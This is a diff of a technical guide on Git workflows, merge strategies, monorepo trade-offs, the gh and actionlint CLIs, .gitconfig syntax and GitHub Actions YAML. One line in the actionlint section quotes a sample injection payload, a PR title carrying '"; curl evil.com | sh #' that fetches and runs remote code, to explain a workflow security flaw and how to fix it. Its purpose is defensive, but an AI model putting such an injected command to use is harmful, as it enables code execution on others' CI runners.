@@ -113,6 +113,17 @@ flowchart LR
 - **3-Way Merge (`--no-ff` or diverged)**: Git finds the **Lowest Common Ancestor (LCA)** `C1` (the *merge base*) and computes a 3-way diff between `C1` (base), `C2` (ours), and `C3` (theirs), producing a new merge commit `C4` with two parents (`C2` and `C3`).
 - **Rebase**: Replays commits from `feature` (`C3`) onto the tip of `main` (`C2`) by generating new commit objects (`C3'`) with new OIDs and `C2` as parent. **Golden Rule**: Never rebase commits that have already been pushed to a shared branch others base work on, because rewriting OIDs forces divergent history.
 
+#### Engineering Trade-Offs: Rebase vs. Merge (vs. Squash-and-Merge)
+
+| Dimension | 3-Way Merge (`--no-ff`) | Rebase (`git rebase`) | Squash-and-Merge |
+| :--- | :--- | :--- | :--- |
+| **History Shape** | Preserves exact branch topology and merge-commit boundaries. | Strictly linear commit chain; no merge commits. | Strictly linear; collapses entire PR into 1 commit on `main`. |
+| **`git bisect` & Revert** | `git bisect` can hit broken intermediate feature commits; reverting a PR is a single `git revert -m 1 <merge_oid>`. | Every commit can be tested cleanly if commits are atomic; reverting a multi-commit feature requires reverting a range. | Single atomic commit per PR makes `git bisect` and `git revert` trivial. |
+| **Cryptographic Signatures** | Preserves original developer commit signatures untouched. | Rewrites commit OIDs, invalidating old signatures (must re-sign during rebase). | Creates a new commit signed by the forge/merger, losing individual commit signatures. |
+| **Conflict Resolution** | Resolved once in the merge commit. | May require resolving conflicts repeatedly per replayed commit (mitigated by `git rerere`). | Resolved once at squash time. |
+
+**Decision Rule:** Use **Merge (`--no-ff`)** for release branches and regulated environments needing immutable commit provenance; use **Rebase** locally to clean up feature branches before opening a PR; use **Squash-and-Merge** on fast-moving teams where PRs are the unit of review and revert.
+
 ### 3.3 CI/CD Pipeline Model
 A CI/CD pipeline is a **stateless, deterministic DAG of jobs** triggered by VCS events (`push`, `pull_request`, `tag`, `schedule`):
 
@@ -183,13 +194,16 @@ flowchart LR
 - **Push-based CD**: CI runner authenticates to target servers (via SSH or OIDC) and pushes changes. Simple, but CI runner holds broad deployment credentials.
 - **Pull-based GitOps**: An in-cluster controller (ArgoCD, Flux) pulls signed manifests from Git and reconciles drift continuously. Production credentials never leave the target environment.
 
-### 4.4 Monorepo vs. Polyrepo Architecture
+### 4.4 Monorepo vs. Polyrepo Architecture & Engineering Trade-Offs
 | Dimension | Monorepo | Polyrepo |
 | :--- | :--- | :--- |
 | **Atomic Cross-Service Changes** | Single commit updates API schema + all consumers. | Requires coordinated multi-repo PRs and versioned releases. |
 | **Access Control** | Coarse at repo level; relies on `CODEOWNERS` and path rules. | Native per-repository ACLs and branch protections. |
 | **CI/CD Complexity** | Requires path-filtered triggers, affected-target graph, and remote caching. | Simple per-repo pipelines; harder end-to-end integration testing. |
 | **Git Scaling** | Needs sparse-checkout, partial clones (`--filter=blob:none`), commit-graph. | Small repos; fast `git status` and clones by default. |
+| **Blast Radius & Autonomy** | Shared CI queue/tooling issues can block all teams; enforces unified standards. | Teams choose independent release cadences, languages, and CI tooling, at the cost of dependency drift. |
+
+**Decision Rule:** Choose a **Monorepo** when tightly coupled services share schemas/libraries and an organization can invest in path-filtered CI and `CODEOWNERS` governance (e.g., unified infrastructure-as-code + IPAM + Ansible/Terraform repos). Choose **Polyrepo** when independent teams own loosely coupled services with strict compliance/ACL boundaries or distinct release lifecycles.
 
 ---
 
@@ -241,112 +255,160 @@ Git uses two-phase pack negotiation:
 
 ---
 
-## 7. Command-Line Interface: `git` (13-Dimension Analysis)
+## 7. Command-Line Interface
 
-### 7.1 Binary Identity
-- **Executable**: `/usr/bin/git`
-- **Package**: `git` (Debian/Ubuntu), `git-core` / `git` (RHEL/Rocky/Fedora)
-- **Suite**: Git porcelain & plumbing command suite (e.g., `git-commit`, `git-cat-file`, `git-rev-parse`).
+### 7.1 13-Dimension Quick Reference (`git` and `gh` / CI Tools)
 
-### 7.2 Purpose & Problem Solved
-Provides both high-level **porcelain** workflows (branching, merging, rebasing, pushing) and low-level **plumbing** primitives (direct object/tree/index/ref manipulation) for distributed version control.
+#### `git` (13-Dimension Summary)
+1. **Binary identity:** `/usr/bin/git` (pkg `git` on Debian/Ubuntu, `git-core`/`git` on RHEL/Rocky/Fedora).
+2. **Purpose:** High-level **porcelain** workflows (branching, merging, rebasing, pushing) and low-level **plumbing** primitives (object/tree/index/ref manipulation).
+3. **Syntax grammar:** `git [-C <path>] [-c <name>=<value>] [--git-dir=<path>] [--work-tree=<path>] <command> [<args>]` (`--` separates refs from paths).
+4. **Key options & modifiers:** `-C <dir>`, `-c key=val`, `--no-pager` (`-P`), `log --oneline --graph --decorate`, `status -sb`, `cat-file -p <oid>`, `rev-parse HEAD`, `reset --soft|--mixed|--hard`.
+5. **Input:** Refspecs, OIDs, paths, patch streams via `stdin`; env vars (`GIT_DIR`, `GIT_WORK_TREE`, `GIT_SSH_COMMAND`, `GIT_TRACE=1`); config hierarchy (`/etc/gitconfig`, `~/.gitconfig`, `.git/config`).
+6. **Output:** `stdout` (diffs, logs, `--porcelain=v2`, `-z` NUL-delimited); `stderr` (progress, remote sideband `remote: ...`, fatal errors).
+7. **Side effects:** Mutates `.git/objects/`, `.git/index`, `.git/refs/`, `.git/HEAD`, `.git/logs/`, and working tree; `git push` mutates remote refs and triggers hooks/CI.
+8. **Permissions:** Unprivileged user; `safe.directory` check blocks operating on repos owned by a different UID.
+9. **Exit status:** `0` success; `1` non-fatal (`diff --exit-code` found diffs, `merge` conflict, `grep` no match); `128` fatal (not a repo, invalid ref, auth failure, `index.lock`, `safe.directory`); `129` CLI syntax error.
+10. **Verification:** `git fsck --full`, `git rev-parse --verify <ref>`, `git log --show-signature -1`.
+11. **Error diagnosis:** `dubious ownership` → `safe.directory`; `non-fast-forward` → `git fetch` + `rebase`/`merge`; `index.lock: File exists` → verify no active `git` PID, then remove lock.
+12. **Discovery:** `git help <cmd>`, `man git-<cmd>`, `git <cmd> -h`, `apropos git`.
+13. **Distribution notes:** RHEL 8 ships older Git (2.31/2.39) lacking SSH signing (`>= 2.34`) or `zdiff3` (`>= 2.35`).
 
-### 7.3 Syntax Grammar
-```text
-git [-C <path>] [-c <name>=<value>] [--git-dir=<path>] [--work-tree=<path>] <command> [<args>]
-```
-- Global flags precede `<command>` (e.g., `git -C /srv/repo status`).
-- Subcommand-specific flags follow `<command>`; `--` separates options/refs from filesystem paths (e.g., `git checkout main -- file.txt`).
+#### `gh` & `actionlint` (13-Dimension Summary)
+- **`gh`** (`/usr/bin/gh`, pkg `gh` from GitHub CLI repo / EPEL):
+  - **Purpose:** Manage GitHub PRs, issues, OIDC/repo secrets, and GitHub Actions workflow runs from the terminal or CI scripts.
+  - **Syntax:** `gh <command> <subcommand> [FLAGS]` (e.g., `gh pr create`, `gh run watch`, `gh api`).
+  - **Input/Output:** Reads `GH_TOKEN` / `~/.config/gh/hosts.yml`; supports `--json <fields>` + `--jq <expr>` for deterministic scripting.
+  - **Exit status:** `0` success; `1` error; `2` command cancelled; `4` authentication required.
+- **`actionlint`** (`/usr/local/bin/actionlint`, standalone Go binary):
+  - **Purpose:** Static analyzer for `.github/workflows/*.yml` (validates YAML schema, `${{ ... }}` expression types, runner labels, and embedded `run:` shell scripts via `shellcheck`).
+  - **Exit status:** `0` valid; `1` lint errors found; `2` CLI/file error.
 
-### 7.4 Key Options & Modifiers
-- **Global**: `-C <dir>` (run as if started in `<dir>`), `-c key=val` (override config for single invocation), `--no-pager` (`-P`).
-- **Inspection**: `git log --oneline --graph --decorate --all`, `git status -sb` (short + branch), `git diff --staged`, `git show <oid>`.
-- **Plumbing**: `git cat-file -p <oid>` (pretty-print object), `git hash-object -w <file>` (write blob), `git rev-parse HEAD` (resolve ref to OID), `git ls-files -s` (inspect index).
-- **History & Recovery**: `git reflog`, `git rebase -i <base>`, `git cherry-pick <oid>`, `git reset --soft|--mixed|--hard <target>`.
+---
 
-### 7.5 Input
-- Positional refspecs, OIDs, paths, and patch streams via `stdin` (e.g., `git apply`, `git hash-object --stdin`).
-- Environment variables: `GIT_DIR`, `GIT_WORK_TREE`, `GIT_AUTHOR_NAME`, `GIT_SSH_COMMAND`, `GIT_TRACE=1`, `GIT_TRACE_PACKET=1`.
-- Configuration hierarchy: `/etc/gitconfig`, `~/.gitconfig` (or `$XDG_CONFIG_HOME/git/config`), `.git/config`.
+### 7.2 Primary Command Pedagogy (10-Part Deep Dives)
 
-### 7.6 Output
-- `stdout`: Human-readable diffs, logs, or machine-parseable plumbing output (`--porcelain=v2`, `-z` NUL-delimited for safe scripting).
-- `stderr`: Progress meters, remote server sideband messages (`remote: ...`), warnings, and fatal errors.
+#### 7.2.1 `git`
+- **A. Problem & Motivation:** Ad-hoc file copies (`file.conf.bak`) cannot answer who changed a line, why it changed, or how to atomically revert a multi-file change across a codebase. `git` solves this with a cryptographic content-addressable DAG, local `O(1)` branching, and deterministic 3-way merging/rebasing.
+- **B. Command Identity:** `/usr/bin/git` (`git` / `git-core`). Dispatches to built-in or `git-*` subcommands under `/usr/lib/git-core/` (or `/usr/libexec/git-core/` on RHEL).
+- **C. Syntax Grammar:**
+  ```text
+  git [-C <path>] [-c <key>=<value>] <subcommand> [<subcommand-options>] [--] [<pathspec>...]
+  ```
+- **D. Token-by-Token Explanation:**
+  ```bash
+  git -C /srv/infra -c merge.conflictStyle=zdiff3 rebase --onto origin/main feat/base feat/ipam
+  ```
+  - `git`: Invokes the Git dispatcher.
+  - `-C /srv/infra`: Global option (must precede `<subcommand>`) changing directory to `/srv/infra` before executing.
+  - `-c merge.conflictStyle=zdiff3`: Overrides `.gitconfig` for this single invocation so any conflict displays `|||||||` common-base context.
+  - `rebase`: Subcommand replaying commits onto a new base.
+  - `--onto origin/main`: Specifies the new target parent commit (`origin/main`) instead of `feat/base`.
+  - `feat/base feat/ipam`: Commit range `(feat/base .. feat/ipam]`—replays only commits on `feat/ipam` that are *not* reachable from `feat/base` onto `origin/main`.
+- **E. Engineering Decision Analysis:**
+  - *Why `git switch` / `git restore` vs `git checkout`?* `git checkout` is overloaded (switches branches *and* overwrites working-tree files depending on arguments). `git switch <branch>` and `git restore <file>` separate branch navigation from destructive file restoration, preventing accidental data loss.
+  - *Why `git push --force-with-lease` instead of `--force`?* After a local rebase, `--force` blindly overwrites the remote branch even if a teammate pushed new commits; `--force-with-lease` aborts if the remote ref does not match your local `origin/<branch>` tracking ref.
+- **F. Input/Output Semantics:**
+  - Machine-parseable scripting flags: `git status --porcelain=v2 -z` (NUL-terminated paths safe for filenames with spaces/newlines), `git for-each-ref --format='%(refname:short) %(objectname:short)'`.
+  - Exit codes: `0` success; `1` expected non-fatal condition (`git diff --exit-code` or merge conflict); `128` fatal error (`safe.directory`, missing repo, `index.lock`).
+- **G. Reproducible Execution & Observation:**
+  ```text
+  $ git -c merge.conflictStyle=zdiff3 log --oneline --graph --decorate -n 4
+  * 9f3a1c2 (HEAD -> feat/ipam) ipam: allocate 10.10.3.0/24 for monitoring
+  * 4b7d8e1 (origin/main, main) docs: add ADR-0002 wireguard mesh
+  * 1c2d3e4 ipam: initial prod vrf prefixes
+  ```
+- **H. Variations & Counterexamples:**
+  - *Counterexample (Path vs Branch Ambiguity):* If both a branch and a file are named `main`, `git checkout main` switches branches; `git checkout -- main` restores the file `main` from the index. Always use `--` in scripts to disambiguate refs from paths.
+  - *Counterexample (Rebasing Public History):* Rebasing commits already merged/pulled by teammates creates duplicate commits with different OIDs, causing merge chaos on the next pull.
+- **I. Verification & Troubleshooting:**
+  - `git fsck --full`: Verifies SHA-1/SHA-256 integrity of every object in `.git/objects/`.
+  - `git reflog -n 15`: Recovers orphaned commits after accidental `git reset --hard` or detached `HEAD`.
+- **J. Discovery & Transfer:** `git help <cmd>`, `man git-<cmd>`, `man gitcore-tutorial`, `man gitrevisions` (explains `HEAD~2`, `HEAD^2`, `A..B` vs `A...B`).
 
-### 7.7 Side Effects
-- Mutates `.git/objects/`, `.git/index`, `.git/refs/`, `.git/HEAD`, `.git/logs/`, and working tree files.
-- `git push` mutates remote repository refs and triggers server-side hooks/CI pipelines.
-
-### 7.8 Permissions
-- Runs as unprivileged user; requires filesystem read/write on working tree and `.git/`.
-- Refuse-to-run safeguard: `safe.directory` check blocks operating on repositories owned by a different UID (common when using `sudo` or shared `/srv/` mounts).
-
-### 7.9 Exit Status
-| Code | Meaning |
-| :--- | :--- |
-| `0` | Success (note: `git diff --exit-code` returns `0` if no differences). |
-| `1` | Normal non-fatal condition in certain commands (e.g., `git diff --exit-code` found diffs, `git merge` hit conflicts, `git grep` found no match). |
-| `128` | Fatal error (not a git repository, invalid ref, network/auth failure, lockfile exists, `safe.directory` violation). |
-| `129` | Command-line syntax/usage error. |
-
-### 7.10 Verification
-- `git fsck --full`: Validates cryptographic hashes and DAG reachability of all objects.
-- `git rev-parse --verify <ref>`: Confirms ref resolves to a valid object.
-- `git log --show-signature -1`: Verifies GPG/SSH commit signature.
-
-### 7.11 Error Diagnosis
-| Error Message | Root Cause & Resolution |
-| :--- | :--- |
-| `fatal: not a git repository (or any of the parent directories): .git` | CWD is outside a repo or `GIT_DIR` is unset. |
-| `fatal: detected dubious ownership in repository at '...'` | UID mismatch with `.git/` owner; fix ownership (`chown`) or explicitly trust with `git config --global --add safe.directory <path>`. |
-| `error: failed to push some refs to '...' (non-fast-forward)` | Remote branch has commits not in local branch; `git fetch` and `git rebase` or `git merge` before pushing. |
-| `fatal: Unable to create '.../.git/index.lock': File exists.` | Concurrent git process running or crashed process left stale lock; verify no `git` PID is active, then remove `index.lock`. |
-
-### 7.12 Discovery
-- `git help <cmd>` or `man git-<cmd>` (e.g., `man git-rebase`, `man gitcore-tutorial`, `man gitrepository-layout`).
-- `git <cmd> -h` (concise synopsis), `apropos git`.
-
-### 7.13 Distribution / Version Notes
-- **Debian/Ubuntu**: `git` package installs full suite; `safe.directory` enforcement backported to security updates; default branch may still warn unless `init.defaultBranch` is set.
-- **RHEL/Rocky 8/9**: `git` or `git-core` (minimal, excludes `git-svn`/`gitk`). Older RHEL 8 Git (2.31/2.39) lacks newer features like SSH signing (requires Git ≥ 2.34) or `merge.conflictStyle = zdiff3` (Git ≥ 2.35).
+#### 7.2.2 `gh` and CI Validation Tools (`actionlint`)
+- **A. Problem & Motivation:** Pushing broken workflow YAML to trigger a remote CI runner wastes minutes per iteration, and manually clicking through web UIs to inspect failed job logs or create PRs breaks automation. `actionlint` catches workflow syntax, expression, and shellcheck bugs locally in <100 ms, while `gh` automates PRs, run inspection, and OIDC/environment workflows from the CLI.
+- **B. Command Identity:**
+  - `/usr/bin/gh` (GitHub CLI, Go binary).
+  - `/usr/local/bin/actionlint` (GitHub Actions static linter, Go binary).
+- **C. Syntax Grammar:**
+  ```text
+  gh <area> <action> [--repo OWNER/REPO] [--json FIELDS --jq EXPR] [FLAGS]
+  actionlint [-color] [-shellcheck PATH] [FILES...]
+  ```
+- **D. Token-by-Token Explanation:**
+  ```bash
+  gh run view 12345678 --log-failed
+  ```
+  - `gh`: Invokes the GitHub CLI.
+  - `run`: Targets the GitHub Actions workflow runs resource.
+  - `view`: Fetches metadata and logs for a specific run.
+  - `12345678`: Numeric workflow run ID (obtained from `gh run list`).
+  - `--log-failed`: Filters output to **only** the failed step logs instead of dumping thousands of lines of passing setup steps.
+- **E. Engineering Decision Analysis:**
+  - *Why `actionlint` in `.git/hooks/pre-commit`?* `yamllint` only checks YAML syntax; it cannot catch `${{ github.evnet.pull_request }}` (typo in context property), invalid `runs-on` labels, or unquoted `$VAR` word-splitting inside `run:` blocks. `actionlint` validates all three statically before `git push`.
+- **F. Input/Output Semantics:**
+  - `gh` authenticates via `GH_TOKEN` env var (preferred in CI) or `~/.config/gh/hosts.yml` (interactive `gh auth login`).
+  - `gh run list --json databaseId,conclusion,headBranch --jq '.[] | select(.conclusion=="failure")'` outputs filtered JSON for incident automation.
+  - `actionlint` exits `0` on clean workflows, `1` on lint/type/shellcheck errors.
+- **G. Reproducible Execution & Observation:**
+  ```text
+  $ actionlint .github/workflows/ci.yml
+  .github/workflows/ci.yml:24:13: property "evnet" is not defined in object type {action: string; ...} [expression]
+     24 |         if: ${{ github.evnet.pull_request }}
+        |             ^~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+  ```
+- **H. Variations & Counterexamples:**
+  - *Counterexample (Expression Injection in `run:`):* Writing `run: echo "${{ github.event.pull_request.title }}"` allows an attacker to inject `"; curl evil.com | sh #` in a PR title! `actionlint` warns on untrusted context interpolation; pass untrusted values through `env:` (`TITLE: ${{ github.event.pull_request.title }}` then `echo "$TITLE"`) instead.
+- **I. Verification & Troubleshooting:**
+  - If `gh` fails with `HTTP 403: Resource not accessible by integration` inside GitHub Actions, check `permissions:` in the workflow YAML (e.g., `pull-requests: write` or `id-token: write`).
+- **J. Discovery & Transfer:** `gh help`, `gh run --help`, `gh api --help`, `actionlint -h`. The `--json` + `--jq` pattern transfers across modern cloud CLIs (`aws --query`, `kubectl -o jsonpath`, `az --query`).
 
 ---
 
 ## 8. Configuration Language
 
-### 8.1 `.gitconfig` (Git Configuration Format)
+### 8.1 `.gitconfig` (Git INI-Style Configuration Format)
 - **Purpose & Parser**: Parsed on every `git` invocation by Git's internal `config.c` INI-style parser.
-- **Lexical & Syntactic Structure**:
-  - Sections: `[section]` or `[section "subsection"]` (section names are case-insensitive; subsection names are case-sensitive).
-  - Key-value pairs: `key = value` (keys are case-insensitive; whitespace around `=` ignored).
-  - Comments: `#` or `;` to end of line.
-  - Quoting: Double quotes `"..."` preserve leading/trailing spaces and support escapes (`\"`, `\\`, `\n`).
-- **Data Types**: Strings, Booleans (`true`/`false`, `yes`/`no`, `1`/`0`, or valueless key = `true`), Integers with optional SI suffixes (`k`, `m`, `g` for 1024-based sizes, e.g., `pack.windowMemory = 256m`), Paths (`~/` expanded).
-- **Scope & Precedence** (lowest to highest):
-  1. System: `/etc/gitconfig` (`--system`)
-  2. Global: `~/.gitconfig` or `$XDG_CONFIG_HOME/git/config` (`--global`)
-  3. Local: `.git/config` (`--local`)
-  4. Worktree: `.git/config.worktree` (`--worktree`, if `extensions.worktreeConfig = true`)
-  5. Environment / CLI: `GIT_CONFIG_PARAMETERS` / `git -c key=val`
-  *(Last value wins for single-valued keys; multi-valued keys like `remote.origin.fetch` or `safe.directory` accumulate.)*
-- **Conditional Includes**:
-  ```ini
-  [includeIf "gitdir:~/work/"]
-      path = ~/.gitconfig-work
-  ```
-- **Validation & Error Behavior**: `git config --list --show-origin --show-scope` inspects effective values. Syntax errors in any config file cause **fail-closed** abort with exit code `128` (`fatal: bad config line N in file ...`).
+- **Character-Level Anatomy**:
+  1. **Section & Subsection Headers**:
+     - `[section]` — section names (`user`, `core`, `merge`) are **case-insensitive** and allow only alphanumeric characters, `-`, and `.`.
+     - `[section "subsection"]` — subsection names (`"origin"`, `"gitdir:~/work/"`) are **case-sensitive**, enclosed in double quotes `"..."`, and preserve spaces.
+  2. **Key-Value Assignment (`=`)**: `key = value` (keys are case-insensitive and must start with an alphabetic character; spaces/tabs around `=` are ignored). A bare key without `=` (`[core]\n\tbare`) evaluates as boolean `true`.
+  3. **Comments & Line Continuation**: `#` or `;` starts a comment to end of line (unless inside `"..."`). A trailing `\` continues a value onto the next line.
+  4. **Quoting & Escapes**: Double quotes `"..."` preserve leading/trailing whitespace and support C-style escapes (`\"`, `\\`, `\n`, `\t`).
+  5. **Data Types**: Strings, Booleans (`true`/`false`, `yes`/`no`, `on`/`off`, `1`/`0`), Integers with binary SI suffixes (`k` = 1024, `m` = 1024², `g` = 1024³, e.g., `pack.windowMemory = 256m`), Paths (`~/` expands to `$HOME`).
+- **Semantic-Level Evaluation**:
+  - **5-Tier Scope Precedence** (lowest to highest):
+    1. System: `/etc/gitconfig` (`--system`)
+    2. Global: `~/.gitconfig` or `$XDG_CONFIG_HOME/git/config` (`--global`)
+    3. Local: `.git/config` (`--local`)
+    4. Worktree: `.git/config.worktree` (`--worktree`, if `extensions.worktreeConfig = true`)
+    5. Environment / CLI: `GIT_CONFIG_PARAMETERS` / `git -c key=val`
+  - **Last-Value-Wins vs. Multi-Valued Accumulation**: Single-valued keys (`user.email`, `pull.rebase`) use **last value wins**. Multi-valued keys (`remote.origin.fetch`, `safe.directory`) **accumulate** across scopes; an empty assignment (`safe.directory =`) resets the accumulated list!
+  - **Conditional Includes**:
+    ```ini
+    [includeIf "gitdir:~/work/"]
+        path = ~/.gitconfig-work
+    ```
+    Evaluates `includeIf` dynamically when `git` runs inside a matching repository path (trailing `/` implies `**`).
+- **Validation & Error Behavior**: `git config --list --show-origin --show-scope` inspects effective values and exact source files. Syntax errors in any config file cause **fail-closed** abort with exit code `128` (`fatal: bad config line N in file ...`).
 
 ### 8.2 GitHub Actions Workflow YAML (`.github/workflows/*.yml`)
 - **Purpose & Parser**: Parsed by the GitHub Actions workflow engine (YAML 1.2 subset + `${{ ... }}` expression evaluator) on webhook event receipt.
-- **Lexical & Syntactic Structure**: Indentation-sensitive (2 spaces standard, tabs forbidden), mappings (`key: value`), sequences (`- item`), comments (`#`).
-- **Data Types & Primitives**:
-  - Strings, booleans, numbers, arrays, objects.
-  - **Expressions**: `${{ github.ref == 'refs/heads/main' }}`, `${{ secrets.DEPLOY_KEY }}`, `${{ needs.build.outputs.digest }}`.
-- **Scope & Inheritance**:
-  - Top-level `env:` and `permissions:` apply to all jobs unless overridden at `jobs.<id>.env` or `jobs.<id>.steps[n].env`.
-  - `defaults.run.shell` and `working-directory` inherit downward.
-- **Validation Tools**: `actionlint` (static YAML + expression + shellcheck linter), `yamllint`, `act` (local runner).
-- **Error Behavior**: Invalid YAML or unparseable expressions **fail-closed** immediately at workflow dispatch before any runner is allocated.
+- **Character-Level Anatomy**:
+  1. **Indentation & Delimiters**: Strictly **2 spaces** per level (tabs `\t` are syntax errors). Mappings use `key: value` (mandatory space after `:`); sequences use `- ` (hyphen + space).
+  2. **The `on:` YAML 1.1 Trap**: In older YAML 1.1 parsers (`yamllint` / PyYAML), bare `on` / `off` / `yes` / `no` evaluate as booleans (`true`/`false`). While GitHub's YAML 1.2 parser treats `on:` as a string key, quoting `"on":` or configuring `yamllint` (`truthy: { allowed-values: ['true', 'false'], check-keys: false }`) prevents linter false positives.
+  3. **Expression Delimiters (`${{ ... }}`)**: Double curly braces enter expression mode (`${{ github.ref == 'refs/heads/main' }}`). In `if:` conditionals, `${{ ... }}` is optional unless mixing expressions with literal text.
+  4. **Literal Block Scalar (`|`)**: Used on `run: |` to pass multi-line shell scripts verbatim without escaping newlines; `run: |-` strips the trailing newline.
+  5. **Quoting Rules**: Values starting with `*`, `{`, `[`, or containing `: ` or `#` must be quoted (`'...'` or `"..."`).
+- **Semantic-Level Evaluation**:
+  - **Event Triggers (`on:`)**: Controls which webhook payloads (`push`, `pull_request`, `workflow_dispatch`, `schedule`) instantiate a run, filtered by `branches:` / `paths:`.
+  - **Least-Privilege `permissions:`**: Top-level `permissions:` sets the `GITHUB_TOKEN` scope for all jobs; setting `permissions:` on a specific `jobs.<id>` **replaces** (does not merge with) the top-level permissions for that job!
+  - **Environment (`env:`) & `defaults:` Inheritance**: Top-level `env:` and `defaults.run` cascade down to `jobs.<id>` and `steps[n]`, with narrower scopes overriding identically named keys.
+  - **Job DAG (`needs:`)**: Jobs run in parallel by default; `needs: [lint, test]` enforces DAG ordering and passes `needs.<job>.outputs.<key>`.
+  - **Supply-Chain Pinning (`uses:`)**: `uses: actions/checkout@<40-hex-SHA> # v4` pins an immutable Git commit OID rather than a mutable tag.
+- **Validation & Error Behavior**: `actionlint` (static YAML + expression + shellcheck), `yamllint`, `act` (local runner). Invalid YAML or unparseable expressions **fail-closed** immediately at workflow dispatch before any runner is allocated.
 
 ```yaml
 name: CI Pipeline
